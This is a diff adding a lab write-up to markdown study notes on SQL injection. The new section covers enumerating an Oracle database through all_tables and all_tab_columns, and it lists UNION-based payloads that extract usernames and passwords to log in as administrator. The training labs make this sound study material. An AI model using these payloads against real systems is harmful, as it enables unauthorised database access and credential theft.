@@ -68,3 +68,27 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 **5. Extract Data & Login:**
 *   Payload: `' UNION SELECT NULL, password_aelnpr FROM users_ptvrzb WHERE username_gykwkk = 'administrator'--+`
 *   Result: Extracted admin credentials and logged in to solve the lab.
+
+---
+
+## 🧪 Lab 6: Listing Database Contents on Oracle (Practitioner Level)
+**Concept:** Using Oracle-specific system views (`all_tables`, `all_tab_columns`) to enumerate table/column names and extract credentials.
+
+**1. Determine Columns:**
+*   Used `ORDER BY 1--` and `ORDER BY 2--` (Error at 3 means 2 columns).
+
+**2. Find Text Column:**
+*   Payload: `' UNION SELECT 'abc', NULL FROM dual--+`
+*   Result: Confirmed the 2nd column allows string data. Note the use of the `dual` table, which is mandatory for Oracle.
+
+**3. Enumerate Table Names:**
+*   Payload: `' UNION SELECT NULL, table_name FROM all_tables--+`
+*   Result: Found the table `USERS_LBGPJP`.
+
+**4. Enumerate Column Names:**
+*   Payload: `' UNION SELECT NULL, column_name FROM all_tab_columns WHERE table_name = 'USERS_LBGPJP'--+`
+*   Result: Found columns `USERNAME_VOKZFJ` and `PASSWORD_JMTPTH`.
+
+**5. Extract Data & Login:**
+*   Payload: `' UNION SELECT NULL, PASSWORD_JMTPTH FROM USERS_LBGPJP--+`
+*   Result: Extracted all passwords (the first one belongs to the administrator). Logged in as `administrator` to solve the lab.
